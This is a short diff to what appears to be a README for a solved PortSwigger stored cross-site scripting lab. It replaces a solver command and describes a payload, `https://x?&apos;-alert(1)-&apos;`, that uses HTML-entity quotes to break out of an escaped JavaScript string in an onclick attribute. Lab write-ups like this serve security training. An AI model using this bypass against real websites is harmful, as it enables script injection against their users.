@@ -4,5 +4,5 @@ https://portswigger.net/web-security/cross-site-scripting/contexts/lab-onclick-e
 
 ## Exploit
 
-1. `python portswigger/labs/xss/stored-encoded-angle-brackets-double-quotes-escaped-single-quotes-backslash/solve.py <lab-url>`
+1. `python -m lib.xss.fire <lab-url> --param website --context onclick --form-view '/post?postId=1' --form-field name=clickme --form-field email=x@x.com --form-field comment=x --expect-attr 'a#author'`
 2. The script posts a comment whose Website field is `https://x?&apos;-alert(1)-&apos;` (the `&apos;` is HTML-decoded inside the `onclick` attribute, breaking out of the escaped JS string); open the post page in the lab browser and click the comment author name to fire.
